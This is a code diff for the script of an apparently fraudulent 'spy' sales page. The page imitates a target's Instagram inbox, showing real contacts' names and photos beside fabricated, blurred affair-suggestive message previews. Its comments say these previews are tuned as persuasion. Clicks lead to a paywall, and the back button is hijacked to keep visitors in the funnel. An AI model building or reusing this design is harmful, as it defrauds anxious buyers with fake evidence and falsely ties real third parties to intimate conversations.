+            'tenemos que hablar', 'solo entre nosotros 🤐', 'lo de ayer… 🙈', 'escápate luego',
+            '¿piensas lo mismo que yo?', 'te veo luego 😏'];
+        var texts = notesShuffle(pool, 'notes|' + (TARGET || 'zapspy')).slice(0, 7);
+        var html = '';
+        // "your note" first using target avatar (data URL cacheada a prova de falhas).
+        // Fallback FINAL = iniciais do alvo (nunca o orbe/placeholder cinza).
+        var targetInit = (window.initialsAvatar ? window.initialsAvatar((profile && profile.username) || 'user') : PH);
+        var targetAv = (window.getTargetAvatarDataUrl && window.getTargetAvatarDataUrl()) || proxy(profile.profile_pic_url) || targetInit;
+        html += '<div class="note"><div class="bubble"><span class="nt-txt">Tu nota</span></div>' +
+            '<img src="' + esc(targetAv) + '" alt="tú" onerror="this.onerror=null;this.src=\'' + esc(targetInit) + '\'">' +
+            '<div class="n-name">Tú</div></div>';
+        // Notas dos "amigos" removidas: as mesmas pessoas/fotos ja aparecem na lista
+        // de conversas abaixo (duplicava). Mantemos apenas a nota do alvo ("Your note").
+        host.innerHTML = html;
+        Array.prototype.forEach.call(host.querySelectorAll('.note[data-i]'), function (nd) {
+            nd.addEventListener('click', function () {
+                var i = parseInt(nd.getAttribute('data-i'), 10) || 0;
+                openLock(people[i % Math.max(1, people.length)] || {});
+            });
+        });
+        })();
+
+    /* ---------------- Conversations ---------------- */
+    // Nome de exibicao real (como no Instagram): nome completo se houver,
+    // senao o @usuario. Sem mascarar -> mostra foto + nome reais da mulher.
+    function nameOf(u) {
+        var full = (u.full_name || '').trim();
+        if (full) return full;
+        return (u.username || 'user').replace(/^@+/, '');
+    }
+    // Previews que soam como mensagens reais de IG, mas escancaram o clima de
+    // affair (persuasao sem os selos artificiais de "SUSPICIOUS").
+    // Previews com {n} sao personalizadas com o PRIMEIRO NOME real do suspeito
+    // (ex.: "can't stop thinking about you Camila") -> parece conversa de verdade.
+    // Mix realista: algumas ambíguas/inocentes, poucas claramente suspeitas.
+    // Evita o efeito "bom demais pra ser verdade" (14 mensagens explícitas em fila).
+    var previews = [
+        { t: 'Tú: la pasé tan bien anoche 😊', blur: true },
+        { t: 'envió un mensaje de voz · 0:47', blur: false },
+        { t: '¿podemos hablar luego? 🙈', blur: true },
+        { t: 'no le cuentes a nadie de esto 🤫', blur: true },
+        { t: 'Tú: sigo pensando en ti {n}', blur: true },
+        { t: 'envió una foto', blur: false },
+        { t: '¿estás libre esta noche {n}?', blur: true },
+        { t: 'reaccionó 🔥 a tu foto', blur: false },
+        { t: '2 videollamadas perdidas · 01:12 am', blur: false },
+        { t: 'borra esto después de leer 👀', blur: true },
+        { t: 'Tú: te veías increíble 😍', blur: true },
+        { t: 'le gustó tu mensaje', blur: false },
+        { t: 'llámame cuando estés a solas 🌙', blur: true },
+        { t: 'nuestro secretito 🤫', blur: true }
+    ];
+    function firstNameOf(u) {
+        var f = ((u && u.full_name) || '').trim().split(/\s+/)[0];
+        if (f && /[a-zA-ZÀ-ÿ]/.test(f)) return f;
+        return (((u && u.username) || 'ella').replace(/^@+/, '').split(/[._0-9]/)[0]) || 'ella';
+    }
+    function previewHtml(i, u) {
+        var p = previews[i % previews.length];
+        var t = p.t;
+        if (t.indexOf('{n}') !== -1) {
+            var n = firstNameOf(u); n = n.charAt(0).toUpperCase() + n.slice(1);
+            t = t.replace('{n}', n);
+        }
+        // Blur em TODA a previa da mensagem: so foto, nome e hora (adicionada
+        // fora deste span, no renderConvs) ficam legiveis. Nada de texto claro.
+        return '<span class="cv-blurtext">' + esc(t) + '</span>';
+    }
+    var times = ['ahora', '2 min', '12 min', '48 min', '1 h', '2 h', '3 h', 'ayer', 'ayer', '1 d', '2 d', '3 d', '5 d', '1 sem'];
+    var onlineIdx = { 0: 1, 2: 1, 4: 1, 7: 1 };
+    var CONV_COUNT = Math.max(1, Math.min(14, people.length));  // so a qtde de pessoas REAIS que existir (sem padding fake/repeticao)
+
+    (function renderConvs() {
+        var host = el('convList');
+        var html = '';
+        var ringIdx = { 1: 1, 4: 1 };
+        var camSvg = '<span class="cv-cam"><svg viewBox="0 0 24 24" fill="none" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M3 8.6c0-1.05.85-1.9 1.9-1.9h1.5l.95-1.5h5.3l.95 1.5h1.5c1.05 0 1.9.85 1.9 1.9v6.8c0 1.05-.85 1.9-1.9 1.9H4.9c-1.05 0-1.9-.85-1.9-1.9z"/><circle cx="9.5" cy="12" r="3"/></svg></span>';
+        for (var i = 0; i < CONV_COUNT; i++) {
+            var u = people[i % Math.max(1, people.length)] || {};
+            var unread = i < 5;
+            var dots = unread ? '<span class="cv-dot"></span>' : '';
+            var online = onlineIdx[i] ? '<span class="cv-online"></span>' : '';
+            var ring = ringIdx[i] ? ' ring' : '';
+            html += '<div class="conv" role="button" tabindex="0" data-i="' + i + '">' +
+                '<div class="cv-av' + ring + '">' + imgTag(u.profile_pic_url, u.username || u.full_name) + online + '</div>' +
+                '<div class="cv-body">' +
+                    '<div class="cv-name' + (!!(window.InstaPeople && InstaPeople.isFake && InstaPeople.isFake(u)) ? ' zs-fake-name' : '') + '">' + esc(nameOf(u)) + '</div>' +
+                    '<div class="cv-preview' + (unread ? ' unread' : '') + '">' + previewHtml(i, u) + ' · ' + esc(times[i % times.length]) + '</div>' +
+                '</div>' +
+                '<div class="cv-right">' + dots + camSvg + '</div>' +
+            '</div>';
+        }
+        host.innerHTML = html;
+        Array.prototype.forEach.call(host.querySelectorAll('.conv'), function (row) {
+            row.addEventListener('click', function () {
+                var i = parseInt(row.getAttribute('data-i'), 10) || 0;
+                var u = people[i % Math.max(1, people.length)] || {};
+                openLock(u);
+            });
+        });
+    })();
+
+    /* ---------------- Nav wiring (feed removido do funil) ---------------- */
+    ['navHome', 'navReels', 'navSearch', 'navProfile', 'dmMenu', 'dmFilter'].forEach(function (id) {
+        var n = el(id); if (n) n.addEventListener('click', goCta);
+    });
+    (function setNavAvatar() {
+        var av = el('navAv'); if (!av) return;
+        var init = (window.initialsAvatar ? window.initialsAvatar((profile && profile.username) || 'user') : PH);
+        var src = (window.getTargetAvatarDataUrl && window.getTargetAvatarDataUrl()) || proxy(profile.profile_pic_url) || init;
+        av.onerror = function () { this.onerror = null; this.src = init; };
+        av.src = src;
+    })();
+
+    /* ---------------- Keep user in funnel ---------------- */
+    try { history.pushState(null, '', location.href); } catch (e) {}
+    window.addEventListener('popstate', function () {
+        location.href = carry('cta.html');
+    });
+})();
+    </script>
+</body>
+</html>
